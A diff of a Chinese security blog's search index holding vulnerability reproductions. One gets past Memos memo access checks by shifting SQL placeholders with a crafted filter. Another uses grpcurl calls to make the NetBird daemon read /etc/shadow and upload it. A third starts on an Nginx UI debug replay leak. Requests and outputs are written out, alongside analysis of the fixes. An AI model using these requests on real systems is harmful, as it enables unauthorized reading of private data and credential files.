-<h2 id="多出来的-3-个值顶到了哪里"><a class="anchor" href="#多出来的-3-个值顶到了哪里">#</a> 多出来的 3 个值顶到了哪里</h2>
-<p>filter/helpers.go 的 AppendConditions 对每个 filter 调 CompileToStatement，把 stmt.SQL 拼进 where，再把 stmt.Args 整个 append 进 args。SQLite 的  <code>?</code>  按出现顺序从 1 开始编号，filter 片段之后还有两类占位符：</p>
-<ul>
-<li>ListMemos 自己加的  <code>memo</code> . <code>row_status</code>  = ?（store/db/sqlite/memo.go 第 158 行）；</li>
-<li>访问检查 sqliteMemoAccessPredicate（store/db/sqlite/memo_access.go 第 12 行），里面有 4 个  <code>?</code> ：access_user.id、PRIVATE 子句的 memo.creator_id、space_member.user_id，以及 validState 里的 memo.creator_id。</li>
-</ul>
-<p>不带折叠算子时，args 是 [filter 参数，&quot;NORMAL&quot;, 3, 3, 3, 3]（3 是调用者自己的 id），PRIVATE 子句永远指向调用者。带上 3 个折叠算子后，实际绑定变成：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">#  值                  占位符                          结果</span><br><span class="line">1  &quot;PRIVATE&quot;           filter 的 ?                      过滤条件，照常成立</span><br><span class="line">2  &quot;NORMAL&quot;            memo.row_status = ?              恰好是 API 本来要传的值</span><br><span class="line">3  1                   access_user.id = ?               任意存在的用户 id 都行（这里填 admin）</span><br><span class="line">4  2                   memo.creator_id = ?（PRIVATE）   填 bob 的 id，PRIVATE 子句成立</span><br><span class="line">5  &quot;NORMAL&quot;（API 的）  space_member.user_id = ?          memo 是 PRIVATE，这个分支不生效</span><br><span class="line">6  3（第一个 access 参数） validState 的 creator_id = ?  还是调用者自己</span><br><span class="line">7  3,3,3               没有对应占位符                   被 SQLite 忽略</span><br></pre></td></tr></table></figure>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798491340464-nc5x2-fig2_shift.png?v=6" alt="错位：多出来的值顶进了访问检查的占位符" /></p>
-<h2 id="本地跑一遍"><a class="anchor" href="#本地跑一遍">#</a> 本地跑一遍</h2>
-<p>环境 A 是从 v0.31.0 标签编译的 memos 二进制，SQLite 驱动，监听 127.0.0.1:5231。库里有三个账号：admin（id=1）、bob（id=2）、carol（id=3），bob 写了一条 PRIVATE memo。</p>
-<p>carol 不带 filter 的列表是空的：</p>
-<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/api/v1/memos?pageSize=50</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:5231</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer &lt;carol 的 accessToken&gt;</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">200</span> OK</span><br><span class="line">&#123;&quot;memos&quot;:[],&quot;nextPageToken&quot;:&quot;&quot;&#125;</span><br></pre></td></tr></table></figure>
-<p>把 filter 换成下面这串（URL 编码后放进 query）：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">visibility == &quot;PRIVATE&quot; &amp;&amp; (visibility == &quot;NORMAL&quot; || true) &amp;&amp; (creator_id == 1 || true) &amp;&amp; (creator_id == 2 || true)</span><br></pre></td></tr></table></figure>
-<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/api/v1/memos?pageSize=50&amp;filter=visibility%20%3D%3D%20%22PRIVATE%22%20%26%26%20%28visibility%20%3D%3D%20%22NORMAL%22%20%7C%7C%20true%29%20%26%26%20%28creator_id%20%3D%3D%201%20%7C%7C%20true%29%20%26%26%20%28creator_id%20%3D%3D%202%20%7C%7C%20true%29</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:5231</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer &lt;carol 的 accessToken&gt;</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">200</span> OK</span><br><span class="line">&#123;&quot;memos&quot;:[&#123;&quot;name&quot;:&quot;memos/Lkb9cv6YQw3XkfqkrE3gx2&quot;,&quot;state&quot;:&quot;NORMAL&quot;,&quot;creator&quot;:&quot;users/bob&quot;,&quot;createTime&quot;:&quot;2026-12-28T20:27:59Z&quot;,&quot;updateTime&quot;:&quot;2026-12-28T20:27:59Z&quot;,&quot;content&quot;:&quot;bob private: the vault code is 8823-4471&quot;,&quot;visibility&quot;:&quot;PRIVATE&quot;,&quot;tags&quot;:[],&quot;pinned&quot;:false,...&#125;],&quot;nextPageToken&quot;:&quot;&quot;&#125;</span><br></pre></td></tr></table></figure>
-<p>环境 B 用官方 0.31.0 linux_amd64 release 二进制、另一份 SQLite 库（端口 15235）独立复跑：alice（id=1）、bob（id=2）、carol（id=3），bob 有一条 PRIVATE 的 bob-private-secret-CANARY-160951 和一条 PUBLIC 的 bob-public-note。carol 不带 filter 时只看到 PUBLIC 那条，带上同一个 filter 后返回的是  <code>memos/mpp4hL4UL7oXQA5y5iHfVy</code> ，content 正是那条 PRIVATE 的 canary。</p>
-<h2 id="算子数-用户-id-和另外两个入口"><a class="anchor" href="#算子数-用户-id-和另外两个入口">#</a> 算子数、用户 id 和另外两个入口</h2>
-<ul>
-<li>折叠算子个数：k=1（1 个  <code>|| true</code> ）和 k=2 都返回 0 条，k=3 才返回 1 条。多出来的值要顶过 filter 自己的  <code>?</code>  和 row_status 的  <code>?</code> ，才轮得到 access_user.id 和 memo.creator_id。 <code>|| true</code>  不是唯一能折叠的写法， <code>&amp;&amp; false</code> 、 <code>!false</code>  也会走 combineAnd /combineOr 的同一条分支； <code>visibility == &quot;NORMAL&quot;</code>  这种折叠掉但带字符串参数的比较，只是为了让第 2 个值恰好是 row_status 需要的 NORMAL。</li>
-<li>第 3 个参数不需要是攻击者自己的 id。access_user 那个 EXISTS 只要求 id 存在且 row_status 为 NORMAL，填 admin 的 1 照样通过。第 4 个参数是受害者 id，可以枚举：把 creator_id 依次填 1、2、3、4，只有 2 返回 1 条，其余都是 0。</li>
-<li>6 个占位符的全貌：ListMemos 这条 SQL 上带 filter 的  <code>?</code>  一共 6 个，依次是 filter 自己的 visibility、row_status、access_user.id、PRIVATE 分支的 creator_id、space_member.user_id、validState 的 creator_id（store/db/sqlite/memo.go 第 125、158、177 行，store/db/sqlite/memo_access.go 第 29、22、27、42 行）。filter 后面 API 固定追加 5 个参数（row_status 的 &quot;NORMAL&quot; 和访问检查的 4 个调用者 id），所以算子数决定能顶到第几个占位符：k=3 顶到 PRIVATE 的 creator_id，k=5 时 6 个占位符全部由 filter 里的字面量决定。k=1 到 k=5 每一档的 filter 和返回条数整理在 shift_matrix.json 里。</li>
-<li>k=5 读归档 memo：第 2 个值填 &quot;ARCHIVED&quot;，k=5 的 filter 返回了 bob 的 ARCHIVED PRIVATE memo（state 是 ARCHIVED）。同一个写法 k=4 返回 0，因为第 6 个占位符那时落在访问检查自己的参数上，validState 的  <code>row_status = 'NORMAL' OR (row_status = 'ARCHIVED' AND creator_id = ?)</code>  过不去；把最后一个值换成 3 也返回 0，validState 的 creator_id 必须指向受害者本人。</li>
-<li>k=5 读没加入的 space：bob 在一个 space 里发了一条 visibility=SPACE 的 memo，carol 不是成员。baseline 下 visibility == &quot;SPACE&quot; 返回 0 条；k=5 的 filter 把第 5 个值填 bob 的 2，返回 1 条，正文直接出来。</li>
-<li>这两条 k=5 的 filter 在 26.10.0 上都是 200  <code>&#123;&quot;memos&quot;:[]&#125;</code> 。</li>
-<li>同样的错位也影响 /api/v1/users:stats?filter=...。carol 调它，返回了 users/bob/stats，totalMemoCount=1，memoCreatedTimestamps 是 2026-12-28T20:27:59Z。这个接口不带正文，但计数和时间戳出来了。</li>
-<li>附件列表不受影响。ListAttachments 的 where 里  <code>attachment</code> . <code>creator_id</code>  = ? 排在 filter 前面，第一个参数永远是调用者自己，移位之后这个条件仍然成立，只能看到自己的附件。user 表只出现在 EXISTS 子查询里（比较 id 和 row_status 两列），token 也不在这条 SQL 里，SELECT 列表固定为 memo 的字段。</li>
-</ul>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798490495139-c4cgk-fig4_chain.png?v=3" alt="调用链与受影响入口" /></p>
-<h2 id="26100-的修复"><a class="anchor" href="#26100-的修复">#</a> 26.10.0 的修复</h2>
-<p>008dded 在 filter/render.go 里加了三处：Render 开头先 foldConstants，把  <code>|| true</code>  这类恒真分支在渲染前就折成常量；渲染完再走 checkPlaceholderParity， <code>?</code>  的个数和 args 的长度对不上直接返回错误  <code>filter rendered %d placeholders for %d arguments</code> ；折叠过的子树不会再把 args 带上来。</p>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">func</span> <span class="params">(r *renderer)</span> <span class="title">Render</span><span class="params">(cond Condition)</span> <span class="params">(Statement, error)</span></span> &#123;</span><br><span class="line">	cond = foldConstants(cond)</span><br><span class="line">	<span class="keyword">if</span> c, ok := cond.(*ConstantCondition); ok &#123;</span><br><span class="line">		<span class="keyword">if</span> c.Value &#123;</span><br><span class="line">			<span class="keyword">return</span> Statement&#123;SQL: <span class="string">&quot;&quot;</span>, Args: []any&#123;&#125;&#125;, <span class="literal">nil</span></span><br><span class="line">		&#125;</span><br><span class="line">		<span class="keyword">return</span> Statement&#123;SQL: <span class="string">&quot;1 = 0&quot;</span>, Args: []any&#123;&#125;&#125;, <span class="literal">nil</span></span><br><span class="line">	&#125;</span><br><span class="line"></span><br><span class="line">	result, err := r.renderCondition(cond)</span><br><span class="line">	<span class="keyword">if</span> err != <span class="literal">nil</span> &#123;</span><br><span class="line">		<span class="keyword">return</span> Statement&#123;&#125;, err</span><br><span class="line">	&#125;</span><br><span class="line">	args := r.args</span><br><span class="line">	<span class="keyword">if</span> args == <span class="literal">nil</span> &#123;</span><br><span class="line">		args = []any&#123;&#125;</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">if</span> err := checkPlaceholderParity(result.sql, args, r.dialect, r.placeholderOffset); err != <span class="literal">nil</span> &#123;</span><br><span class="line">		<span class="keyword">return</span> Statement&#123;&#125;, err</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">return</span> Statement&#123;SQL: result.sql, Args: args&#125;, <span class="literal">nil</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>008dded 同时补了 filter/render_test.go 和 store/test/memo_access_test.go 的用例：TestRenderFoldedOperandsDropTheirArgs 固定折叠后参数要清空，TestCheckPlaceholderParityRejectsMismatch 固定计数对不上要报错，TestMemoAccessScopeIgnoresFoldedFilterOperands 用  <code>(creator_id == %d || true) &amp;&amp; visibility == &quot;PUBLIC&quot;</code>  这种写法验证访问检查不再被顶偏。</p>
-<p>同一个 filter 在 26.10.0 上编译出来只剩 1 个参数（ <code>[&quot;PRIVATE&quot;]</code> ），同一个请求返回  <code>&#123;&quot;memos&quot;:[]&#125;</code> ； <code>/api/users/bob:getStats</code>  的 totalMemoCount 也回到 0。顺带一句，26.10.0 把 /api/v1 的 REST 网关移除了，路径换成了 /api/memos 和 /api/users/...，上面的对照请求是按新路径发的。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798491344552-hz2io-fig3_compare.png?v=6" alt="修复前后与算子数边界" /></p>
-<h2 id="修法"><a class="anchor" href="#修法">#</a> 修法</h2>
-<p>根子在折叠节点只改了 SQL 的返回值，没有管已经写进 r.args 的副作用。两条路可以堵：折叠时把 args 一起回滚，或者在 Render 出口加一层占位符计数校验。008dded 两条都做了，前者让参数从一开始就不会多出来，后者兜住以后新加的渲染分支。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>漏洞复现</tag>
-        <tag>CVE-2026-160951</tag>
-        <tag>Memos</tag>
-        <tag>CEL</tag>
-        <tag>SQLite</tag>
       </tags>
   </entry>
   <entry>
@@ -3118,11 +3370,86 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>漏洞分析</tag>
         <tag>RCE</tag>
+        <tag>漏洞分析</tag>
         <tag>CVE-2026-142748</tag>
         <tag>IIS</tag>
         <tag>ASP.NET</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>NetBird 0.76.0 调试包里为什么会出现 /etc/shadow</title>
+    <url>/2026/12/27/netbird-0760-debug-bundle-etc-shadow/</url>
+    <content><![CDATA[<h2 id="netbird-0760-的调试包链"><a class="anchor" href="#netbird-0760-的调试包链">#</a> NetBird 0.76.0 的调试包链</h2>
+<p>12 月 22 日 NetBird 发了 0.76.1，安全公告里写的是一个本地任意文件读（CVE-2026-149154 / GHSA-28q5-j9qm-gx35，CVSS 3.1 5.5，影响 0.75.0 到 0.76.0）。公告把成因归到 RegisterUILog 和 DebugBundle 的配合上，但没给请求样例。我在 netns 里把两个版本各起了一个守护进程，用 uid 65534 调 gRPC 把整条链路跑了一遍，确认只需要两步调用，不需要账号、不需要管理员密码，也不需要外网。</p>
+<a id="more"></a>
+<p><img data-src="/uploads/2026/12/1798404812694-tnfx6-img1_chain.png?v=3" alt="调试包路径" /></p>
+<h2 id="两步调用把文件交出来"><a class="anchor" href="#两步调用把文件交出来">#</a> 两步调用把文件交出来</h2>
+<p>NetBird 桌面端的守护进程以 root 运行，控制面是一个 unix socket（默认 /var/run/netbird.sock）。为了让普通用户身份的桌面 UI 能配置它，这个 socket 对本地所有用户开放，实测 0.76.0 建出来的权限是 0666。</p>
+<p>DebugBundle 本来是为了收集日志排障：它会打一个 zip，里面有配置、状态、路由、pprof 等，还允许调用者给一个 uploadURL，把包上传走。0.76.0 里有两处没设防：</p>
+<ul>
+<li>RegisterUILog (path) 接收调用者给的任意路径，只记下来，不做任何校验。守护进程之后会把它当成「UI 的日志文件」读。</li>
+<li>DebugBundle 打开这个路径时用的是守护进程自己的权限（root），把它写进 zip 的 gui-client.log，然后按 uploadURL 上传。</li>
+</ul>
+<p>于是攻击者把这两步拼起来：注册 /etc/shadow，再要一个上传到 127.0.0.1 的调试包。</p>
+<p>顺带一提，uiLogPath 是 last-writer-wins：谁后调 RegisterUILog，路径就是谁的。桌面上正常运行的 UI 注册的日志路径，另一个本地用户可以直接覆盖。</p>
+<p>socket 权限 0666 不是疏忽：桌面 UI 以登录用户的身份运行，登录、改配置、切 profile 都要走这个 socket。所以 0.76.1 没有去收紧 socket 权限，而是在每个敏感操作上补判断。</p>
+<h2 id="在-netns-里起守护进程"><a class="anchor" href="#在-netns-里起守护进程">#</a> 在 netns 里起守护进程</h2>
+<p>测试在隔离 netns 里做（只有 lo），避免碰宿主。守护进程用 0.76.0 的 linux/amd64 二进制，socket 指到 /run/nblab/netbird.sock；grpcurl 用 v0.76.0 的 client/proto/daemon.proto 调，客户端以 uid 65534 运行。上传端是一个几十行的 Python HTTP 服务：GET 时回 {&quot;url&quot;: &quot;...&quot;, &quot;key&quot;: &quot;...&quot;}，PUT 时把包存下来。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">ip netns <span class="built_in">exec</span> nblab ./netbird-0.76.0 service run \</span><br><span class="line">  --config /root/nb/default.json \</span><br><span class="line">  --daemon-addr unix:///run/nblab/netbird.sock --log-file console</span><br><span class="line"></span><br><span class="line">setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">  ./grpcurl -unix -plaintext -proto daemon.proto \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;path&quot;:&quot;/etc/shadow&quot;&#125;&#x27;</span> /run/nblab/netbird.sock \</span><br><span class="line">  daemon.DaemonService/RegisterUILog</span><br></pre></td></tr></table></figure>
+<p>第一条返回 {}，守护进程日志写的是：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">INFO client/server/debug.go:146: registered UI log path: /etc/shadow</span><br></pre></td></tr></table></figure>
+<h2 id="上传到本机回环"><a class="anchor" href="#上传到本机回环">#</a> 上传到本机回环</h2>
+<p>第二步把 uploadURL 指到本机监听端口：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">  ./grpcurl -unix -plaintext -proto daemon.proto \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;anonymize&quot;:false,&quot;systemInfo&quot;:true,&quot;uploadURL&quot;:&quot;http://127.0.0.1:18080/&quot;&#125;&#x27;</span> \</span><br><span class="line">  /run/nblab/netbird.sock daemon.DaemonService/DebugBundle</span><br></pre></td></tr></table></figure>
+<p>返回：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="attr">&quot;path&quot;</span>: <span class="string">&quot;/tmp/netbird.debug.3618925541.zip&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;uploadedKey&quot;</span>: <span class="string">&quot;lab-key-1&quot;</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>上传协议分两步：守护进程先 GET <uploadURL>?id=&lt;sha256 (managementURL)&gt;，从返回的 JSON 里取 url 字段，再把 zip PUT 过去。监听端收到了 26,528 字节的 PUT，解开就是调试包。zip 是在临时目录生成的 netbird.debug.&lt; 随机数 &gt;.zip，属主 root、权限 0600，但内容已经通过 PUT 发出来了。gui-client.log 有 34 行，第一行是：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">root:$1$…:20795:0:99999:7:::</span><br></pre></td></tr></table></figure>
+<p>包里其它文件是 config.txt、status.txt、interfaces.txt、routes.txt、resolv.conf、sysctls.txt、stack_trace.txt 和几个 pprof。</p>
+<p>这里有个变体值得记一笔：0.76.0 打开 UI 日志时跟普通 os.Open 一样，会跟随符号链接。我放了一个 /tmp/nblab/sym/gui-client.log -&gt; /etc/shadow 的链接，RegisterUILog 传这个路径，结果一样把 shadow 读出来。也就是说，就算只补一个文件名后缀检查，链接这条仍然走得通。</p>
+<h2 id="0761-改了三处"><a class="anchor" href="#0761-改了三处">#</a> 0.76.1 改了三处</h2>
+<p><img data-src="/uploads/2026/12/1798404816548-bod4q-img2_gates.png?v=3" alt="三处校验" /></p>
+<p>PR #6975 把这条链拆成三个点。</p>
+<p>第一处是 RegisterUILog 本身（client/server/debug.go）。它现在要求控制通道能识别调用者（unix socket 上的 SO_PEERCRED），并要求路径是绝对路径、本地路径，文件名必须是 gui-client.log，UNC 和设备路径也拒绝：</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> _, ok := ipcauth.CallerIdentity(callerCtx); !ok &#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">nil</span>, gstatus.Error(codes.PermissionDenied,</span><br><span class="line">        <span class="string">&quot;registering a UI log path requires a control channel that carries the caller&#x27;s identity&quot;</span>)</span><br><span class="line">&#125;</span><br><span class="line">path := filepath.Clean(req.GetPath())</span><br><span class="line"><span class="keyword">if</span> !filepath.IsAbs(path) || filepath.Base(path) != uiLogFileName &#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">nil</span>, gstatus.Errorf(codes.InvalidArgument, <span class="string">&quot;UI log path must be an absolute path ending in %s&quot;</span>, uiLogFileName)</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>第二处在打包时（client/internal/ipcauth/ownedfile_unix.go）。它用 O_NOFOLLOW|O_NONBLOCK 打开，再对打开后的 fd 做 stat，要求普通文件且 st_uid 等于调用者 uid，root 例外：</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line">f, err := os.OpenFile(path, os.O_RDONLY|syscall.O_NOFOLLOW|syscall.O_NONBLOCK, <span class="number">0</span>)</span><br><span class="line">...</span><br><span class="line">stat, ok := info.Sys().(*syscall.Stat_t)</span><br><span class="line">...</span><br><span class="line"><span class="keyword">return</span> stat.Uid == id.UID, <span class="literal">nil</span></span><br></pre></td></tr></table></figure>
+<p>第三处是上传地址（client/server/debug_gate.go）。只允许 https；默认的官方上传服务（<span class="exturl" data-url="aHR0cDovL3VwbG9hZC5kZWJ1Zy5uZXRiaXJkLmlv">upload.debug.netbird.io</span>）继续对所有人开放，其他主机和 --upload-bundle-insecure 都要求 root。</p>
+<p>三处对应公告里的三条：限制注册路径、以请求者身份打开日志、限制上传目的地。只做文件名检查是不够的，符号链接那条照样能把文件读出来；三处一起改，链才断。</p>
+<h2 id="0761-上重跑"><a class="anchor" href="#0761-上重跑">#</a> 0.76.1 上重跑</h2>
+<p><img data-src="/uploads/2026/12/1798404820531-ray7u-img3_compare.png?v=3" alt="版本对照" /></p>
+<p>用同一套命令、同一份 proto 再打 0.76.1，三处都换成了具体错误：</p>
+<ul>
+<li>RegisterUILog (/etc/shadow) 返回 InvalidArgument：UI log path must be an absolute path ending in gui-client.log</li>
+<li>uploadURL 用 http 返回 InvalidArgument：upload URL must use https, got scheme &quot;http&quot;</li>
+<li>uploadURL 用 https 但非默认主机返回 PermissionDenied：Uploading a debug bundle to an upload service other than the default one requires root.</li>
+<li>注册 root 名下的 gui-client.log 时注册能过，打包时日志报「... is not owned by the caller (uid=65534 gid=65534)」，文件没进包</li>
+<li>符号链接那条报 too many levels of symbolic links（O_NOFOLLOW 拦下）</li>
+<li>在 /var/tmp 里给 /etc/shadow 建硬链接（同名 gui-client.log），注册能过，打包同样报 not owned by the caller</li>
+<li>调用者自己名下、名为 gui-client.log 的文件照常进包；默认官方上传地址对普通调用者放行（netns 里没网，连接失败停在 dial 阶段）</li>
+</ul>
+<h2 id="同一个-socket-上的其它-rpc"><a class="anchor" href="#同一个-socket-上的其它-rpc">#</a> 同一个 socket 上的其它 RPC</h2>
+<p>顺着这条线，我把 0.76.0 的 DaemonService 里其它接口也以 uid 65534 点了一遍。这个 socket 本来就对本地用户开放（桌面 UI 以普通用户身份跑），所以不能靠「未鉴权」三个字下结论，要看每个接口有没有单独做权限判断。实测：</p>
+<ul>
+<li>Status、GetLogLevel、SetLogLevel、GetFeatures、ForwardingRules、GetActiveProfile 都直接返回</li>
+<li>CleanState (all=true) 返回 {}，会清掉状态；AddProfile (username=&quot;root&quot;, ...) 返回一个 id，并在 /var/lib/netbird/root/ 下写出一个 profile 文件；SwitchProfile (username=&quot;root&quot;, ...) 也返回成功</li>
+<li>SetConfig 里把 root 配置的 managementUrl 改成另一个地址返回 {}，配置文件确实被改写；但同一接口把 serverSSHAllowed 设成 true 会被拒：Enabling the NetBird SSH server requires root.</li>
+<li>0.76.1 对 CleanState、AddProfile 这几条没有变化，PR 只动了调试包这条路</li>
+</ul>
+<p>这说明守护进程是按「每个操作值不值得拦」来加判断的，不是按调用者身份统一鉴权。调试包这条链恰好两个操作都没设防，才被串成任意文件读。SetConfig 能改 managementUrl 这一点是否算问题，要看桌面端的使用模型，公告里没有提，这里只记现象。</p>
+<h2 id="怎么修"><a class="anchor" href="#怎么修">#</a> 怎么修</h2>
+<p>0.76.1 已经包含三处修改，升级即可。暂时升不了的环境，得明白这条链依赖的是 socket 对本地用户可写，把权限收紧会影响桌面 UI；更实际的做法是盯住 0.76.1 的发布，或者把跑 NetBird 的账号单独隔开。</p>
+<p>（披露：GHSA-28q5-j9qm-gx35，报告者 Frederick Stempfle / Whitelisthackers。）</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>漏洞分析</tag>
+        <tag>NetBird</tag>
+        <tag>Linux</tag>
       </tags>
   </entry>
   <entry>
@@ -3197,86 +3524,223 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>nginx</tag>
         <tag>漏洞分析</tag>
+        <tag>nginx</tag>
         <tag>TLS 1.3</tag>
         <tag>CVE-2026-141128</tag>
         <tag>事件驱动</tag>
       </tags>
   </entry>
   <entry>
-    <title>NetBird 0.76.0 调试包里为什么会出现 /etc/shadow</title>
-    <url>/2026/12/27/netbird-0760-debug-bundle-etc-shadow/</url>
-    <content><![CDATA[<h2 id="netbird-0760-的调试包链"><a class="anchor" href="#netbird-0760-的调试包链">#</a> NetBird 0.76.0 的调试包链</h2>
-<p>12 月 22 日 NetBird 发了 0.76.1，安全公告里写的是一个本地任意文件读（CVE-2026-149154 / GHSA-28q5-j9qm-gx35，CVSS 3.1 5.5，影响 0.75.0 到 0.76.0）。公告把成因归到 RegisterUILog 和 DebugBundle 的配合上，但没给请求样例。我在 netns 里把两个版本各起了一个守护进程，用 uid 65534 调 gRPC 把整条链路跑了一遍，确认只需要两步调用，不需要账号、不需要管理员密码，也不需要外网。</p>
+    <title>Nginx UI 2.5.3 的 /api/debug 回放：只读 token 读到了密码和管理员 JWT</title>
+    <url>/2026/12/29/nginx-ui-debug-request-replay-api-read-token/</url>
+    <content><![CDATA[<h2 id="只读-token-读到的不是日志是请求本身"><a class="anchor" href="#只读-token-读到的不是日志是请求本身">#</a> 只读 token 读到的不是日志，是请求本身</h2>
+<p>Nginx UI 2.5.3 依赖的 cosy 框架带一个 debug 包， <code>router/routers.go</code>  第 91 行把它的路由挂在  <code>/api/debug</code>  下，和业务接口共用同一个带  <code>AuthRequired()</code>  的路由组。路由背后是一个内存里的请求回放：每条被审计的请求，method、URL、header、请求体、响应体、SQL 日志都在里面，最多留 100 条。</p>
+<p>2.5.3 这版开始发带 scope 的服务 token（ <code>nui_pat_</code>  前缀）。只读的  <code>api:read</code>  token 能调的接口里就有  <code>/api/debug/requests</code> 。翻出来的请求体里有新建用户时提交的明文密码、DNS 凭据里的  <code>api_token</code> ； <code>/api/login</code>  那条回放的响应体里还有完整的管理员 JWT，拿它调  <code>/api/service_tokens</code>  可以再签一个  <code>api:write</code>  token，返回 201。</p>
 <a id="more"></a>
-<p><img data-src="/uploads/2026/12/1798404812694-tnfx6-img1_chain.png?v=3" alt="调试包路径" /></p>
-<h2 id="两步调用把文件交出来"><a class="anchor" href="#两步调用把文件交出来">#</a> 两步调用把文件交出来</h2>
-<p>NetBird 桌面端的守护进程以 root 运行，控制面是一个 unix socket（默认 /var/run/netbird.sock）。为了让普通用户身份的桌面 UI 能配置它，这个 socket 对本地所有用户开放，实测 0.76.0 建出来的权限是 0666。</p>
-<p>DebugBundle 本来是为了收集日志排障：它会打一个 zip，里面有配置、状态、路由、pprof 等，还允许调用者给一个 uploadURL，把包上传走。0.76.0 里有两处没设防：</p>
+<h2 id="请求回放是怎么攒起来的"><a class="anchor" href="#请求回放是怎么攒起来的">#</a> 请求回放是怎么攒起来的</h2>
+<p>Nginx UI 的 HTTP 栈在  <code>router/routers.go</code>  第 89 到 91 行：</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line">g := root.Group(<span class="string">&quot;/&quot;</span>, middleware.AuthRequired(), middleware.Proxy())</span><br><span class="line">&#123;</span><br><span class="line">    debug.InitRouter(g)</span><br></pre></td></tr></table></figure>
+<p><code>debug</code>  是  <code>github.com/uozi-tech/cosy/debug</code> ，2.5.3 的 go.mod 里是 cosy v1.34.1。这个包的  <code>auto_init.go</code>  末尾有一个  <code>func init() &#123; AutoInit() &#125;</code> ，只要被 import，就会调  <code>InitDebugSystem</code> ，把 monitor reporter 注册到 logger 上。</p>
+<p>回放的原料来自同一套审计中间件。cosy 的  <code>logger.AuditMiddleware</code>  把  <code>c.Request.Body</code>  包成 TeeReader，读的时候顺手抄一份（上限  <code>maxAuditBodyBufferSize = 64 * 1024</code> ， <code>logger/middleware.go</code>  第 25 行）；响应侧用它自己包的  <code>responseWriter</code>  抄一份。请求结束后，这些字段连同  <code>req_header</code> 、 <code>session_logs</code> 、 <code>call_stack</code>  一起进 logMap，再由  <code>monitorReporter(requestId, logMap)</code>  送进  <code>MonitorHub</code>  的环形缓冲。 <code>debug/init.go</code>  第 33 行给的  <code>HistoryRequestLimit</code>  是 100。</p>
+<p><code>debug/router.go</code>  挂出来的路由有这些（ <code>InitRouter</code>  内部再套一层  <code>/debug</code> ，外层是  <code>/api</code> ）：</p>
 <ul>
-<li>RegisterUILog (path) 接收调用者给的任意路径，只记下来，不做任何校验。守护进程之后会把它当成「UI 的日志文件」读。</li>
-<li>DebugBundle 打开这个路径时用的是守护进程自己的权限（root），把它写进 zip 的 gui-client.log，然后按 uploadURL 上传。</li>
+<li><code>GET /api/debug/requests</code> 、 <code>GET /api/debug/request/:id</code></li>
+<li><code>GET /api/debug/requests/history</code> 、 <code>GET /api/debug/requests/active</code> 、 <code>POST /api/debug/requests/search</code></li>
+<li><code>GET /api/debug/system</code> 、 <code>/heap</code> 、 <code>/goroutines</code> 、 <code>/stats</code> 、 <code>/connections</code> 、 <code>/monitor</code></li>
+<li><code>pprof.RouteRegister(g, &quot;/pprof&quot;)</code></li>
+<li><code>GET /api/debug/ws</code> 、 <code>GET /api/debug/ui/*filepath</code></li>
 </ul>
-<p>于是攻击者把这两步拼起来：注册 /etc/shadow，再要一个上传到 127.0.0.1 的调试包。</p>
-<p>顺带一提，uiLogPath 是 last-writer-wins：谁后调 RegisterUILog，路径就是谁的。桌面上正常运行的 UI 注册的日志路径，另一个本地用户可以直接覆盖。</p>
-<p>socket 权限 0666 不是疏忽：桌面 UI 以登录用户的身份运行，登录、改配置、切 profile 都要走这个 socket。所以 0.76.1 没有去收紧 socket 权限，而是在每个敏感操作上补判断。</p>
-<h2 id="在-netns-里起守护进程"><a class="anchor" href="#在-netns-里起守护进程">#</a> 在 netns 里起守护进程</h2>
-<p>测试在隔离 netns 里做（只有 lo），避免碰宿主。守护进程用 0.76.0 的 linux/amd64 二进制，socket 指到 /run/nblab/netbird.sock；grpcurl 用 v0.76.0 的 client/proto/daemon.proto 调，客户端以 uid 65534 运行。上传端是一个几十行的 Python HTTP 服务：GET 时回 {&quot;url&quot;: &quot;...&quot;, &quot;key&quot;: &quot;...&quot;}，PUT 时把包存下来。</p>
